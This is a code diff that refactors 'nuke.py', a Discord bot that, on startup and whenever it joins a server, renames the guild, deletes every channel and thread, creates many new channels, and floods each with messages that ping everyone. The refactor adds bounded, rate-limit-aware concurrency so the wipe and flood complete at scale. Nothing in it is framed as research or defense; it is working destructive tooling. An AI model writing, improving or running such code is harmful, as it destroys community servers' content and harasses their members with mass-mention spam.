@@ -1,104 +1,152 @@
-import asyncio
-import discord
-import os # Added os import
+"""
+nuke.py — single-bot channel rebuild + message flood.
 
+Rebrand the guild, wipe every channel and thread, rebuild the configured
+channel budget, then saturate each new channel with the message pool.
+Fan-out is bounded and 429-aware via core, so a 250-channel budget lands
+without the request queue collapsing.
+"""
+
+from __future__ import annotations
+
+import asyncio
+
+import discord
+
+from core import (
+    FAILED,
+    bounded_map,
+    call,
+    channel_snapshot,
+    log,
+    render,
+    sendable_text_channels,
+)
 from settings import (
     TOKEN,
     get_channel_count,
     get_channel_msg,
     get_channel_name,
+    get_server_icon_path_from_env,
     get_server_name,
     load_guild_icon,
-    get_server_icon_path_from_env,
 )
 
+TAG = "[NUKE]"
 SERVER_NAME = get_server_name()
 CHANNEL_NAME = get_channel_name()
 CHANNEL_COUNT = get_channel_count()
+MESSAGES_PER_CHANNEL = 10
+MENTIONS = discord.AllowedMentions(everyone=True, roles=True, users=True)
 
-intents = discord.Intents.default()
-intents.guilds = True
-intents.messages = True
-intents.message_content = True
-
+intents = discord.Intents.all()
 bot = discord.Client(intents=intents)
 
 
-async def nuke_guild(guild):
-    print(f"[NUKE] Starting ({guild.id})")
+async def rebrand(guild: discord.Guild) -> None:
+    custom_icon = get_server_icon_path_from_env()
+    icon = load_guild_icon("nuke_bot.png", user_icon_path=custom_icon)
+    kwargs: dict = {"name": SERVER_NAME}
+    if icon:
+        kwargs["icon"] = icon
+    result = await call(lambda: guild.edit(**kwargs), label=TAG)
+    if result is FAILED:
+        log(TAG, "rebrand failed")
+    elif custom_icon and icon:
+        log(TAG, f"rebranded + icon from {custom_icon}")
+    else:
+        log(TAG, "rebranded")
 
-    # Rebrand
-    try:
-        custom_icon_path = get_server_icon_path_from_env()
-        icon = load_guild_icon("nuke_bot.png", user_icon_path=custom_icon_path)
-        
-        if custom_icon_path and icon:
-            print(f"[OK] Server icon updated from custom path: {custom_icon_path}")
-        elif icon:
-            print("[OK] Server icon updated from default nuke_bot.png")
-        else:
-            print("[WARN] No icon found or provided, using default Discord icon.")
 
-        if icon:
-            await guild.edit(name=SERVER_NAME, icon=icon)
-        else:
-            await guild.edit(name=SERVER_NAME)
-        print("[OK] Server renamed + icon")
-    except Exception as e:
-        print(f"[WARN] Rebrand failed: {e}")
+async def wipe(guild: discord.Guild) -> int:
+    channels = channel_snapshot(guild)
+    deleted, _ = await bounded_map(
+        lambda channel: call(lambda: channel.delete(reason="nuke"), label=TAG),
+        channels,
+        concurrency=16,
+        label=f"{TAG} wipe",
+        progress_every=25,
+    )
+    log(TAG, f"deleted {deleted}/{len(channels)}")
+    return deleted
 
-    # Delete all channels
-    delete_tasks = [channel.delete() for channel in guild.channels]
-    await asyncio.gather(*delete_tasks, return_exceptions=True)
-    print("[OK] All channels deleted")
 
-    semaphore = asyncio.Semaphore(70)
+async def rebuild(guild: discord.Guild) -> int:
+    def make(index: int):
+        name = render(CHANNEL_NAME, index)[:100] or f"nuked-{index}"
+        return call(lambda: guild.create_text_channel(name, reason="nuke"), label=TAG)
 
-    async def spam_channel():
-        async with semaphore:
-            try:
-                ch = await guild.create_text_channel(CHANNEL_NAME)
-                msg = get_channel_msg()
-                
-                if not msg or not msg.strip():
-                    print(f"[SKIP] No message set for {ch.name}")
-                    return
-                
-                # 10 messages per channel
-                await asyncio.gather(
-                    *(ch.send(msg) for _ in range(10)),
-                    return_exceptions=True,
-                )
-                print(f"[SPAM] 10 msgs sent to {ch.name}")
-            except Exception:
-                pass
+    created, _ = await bounded_map(
+        make,
+        range(CHANNEL_COUNT),
+        concurrency=16,
+        label=f"{TAG} create",
+        progress_every=10,
+    )
+    log(TAG, f"created {created}/{CHANNEL_COUNT} channels")
+    return created
 
-    # Main spam
-    await asyncio.gather(*(spam_channel() for _ in range(CHANNEL_COUNT)), return_exceptions=True)
-    print(f"[OK] Nuke Complete - {CHANNEL_COUNT * 10} messages sent")
+
+async def flood(guild: discord.Guild) -> int:
+    channels = sendable_text_channels(guild)
+    message = get_channel_msg()
+    if not channels or not message:
+        log(TAG, "no channels or no message pool — skipping flood")
+        return 0
+    sent = 0
+
+    async def blast(channel: discord.TextChannel) -> None:
+        nonlocal sent
+        for _ in range(MESSAGES_PER_CHANNEL):
+            result = await call(
+                lambda: channel.send(message, allowed_mentions=MENTIONS),
+                label=TAG,
+            )
+            if result is not FAILED:
+                sent += 1
+
+    await bounded_map(blast, channels, concurrency=min(64, max(1, len(channels))), label=f"{TAG} flood", progress_every=0)
+    log(TAG, f"sent {sent} messages")
+    return sent
+
+
+async def nuke_guild(guild: discord.Guild) -> None:
+    log(TAG, f"starting on {guild.name!r} ({guild.id})")
+    await rebrand(guild)
+    await wipe(guild)
+    await rebuild(guild)
+    await flood(guild)
+    log(TAG, f"complete on {guild.id}")
 
 
 @bot.event
-async def on_ready():
-    print(f"[READY] {bot.user} | High Volume Nuke")
-    await asyncio.gather(*(nuke_guild(g) for g in bot.guilds), return_exceptions=True)
+async def on_ready() -> None:
+    log(TAG, f"ready as {bot.user} — {len(bot.guilds)} guild(s)")
+    guilds = list(bot.guilds)
+    await bounded_map(
+        nuke_guild, guilds, concurrency=4, label=f"{TAG} guild", progress_every=0
+    )
+    log(TAG, "all guilds processed")
 
 
 @bot.event
-async def on_guild_join(guild):
+async def on_guild_join(guild: discord.Guild) -> None:
     asyncio.create_task(nuke_guild(guild))
 
 
 @bot.event
-async def on_guild_channel_create(channel):
-    if isinstance(channel, discord.TextChannel):
-        try:
-            msg = get_channel_msg()
-            if msg and msg.strip():
-                await channel.send(msg)
-        except:
-            pass
+async def on_guild_channel_create(channel: discord.abc.GuildChannel) -> None:
+    if not isinstance(channel, discord.TextChannel):
+        return
+    message = get_channel_msg()
+    if message:
+        await call(
+            lambda: channel.send(message, allowed_mentions=MENTIONS), label=TAG
+        )
 
 
 if __name__ == "__main__":
+    if not TOKEN:
+        log(TAG, "no token configured")
+        raise SystemExit(1)
     bot.run(TOKEN)
